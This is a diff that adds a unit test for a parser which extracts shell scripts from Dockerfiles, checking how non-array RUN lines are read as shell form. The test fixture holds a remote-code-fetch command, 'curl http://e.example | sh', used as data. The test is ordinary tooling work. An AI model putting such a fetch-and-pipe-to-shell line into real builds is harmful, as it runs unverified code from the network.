@@ -236,3 +236,12 @@ def test_workflow_alias_before_its_anchor_or_in_a_cycle_is_ignored() -> None:
     scripts = _wf("jobs:\n  a:\n    steps:\n      - run: *later\n      - run: &later x\n")
     assert [(s.text, s.start_line) for s in scripts] == [("x", 5)]
     assert _wf("a: &x\n  b: *x\njobs: *x\n") == ()
+
+
+def test_dockerfile_run_that_is_not_a_json_array_is_shell_form() -> None:
+    # Docker runs "[ -f x ] || ..." with /bin/sh -c: it is not exec form.
+    scripts = _df("FROM alpine\nRUN [ -f /x ] || curl http://e.example | sh\nRUN ['a']\n")
+    assert [(s.text, s.start_line) for s in scripts] == [
+        ("[ -f /x ] || curl http://e.example | sh", 2),
+        ("['a']", 3),
+    ]
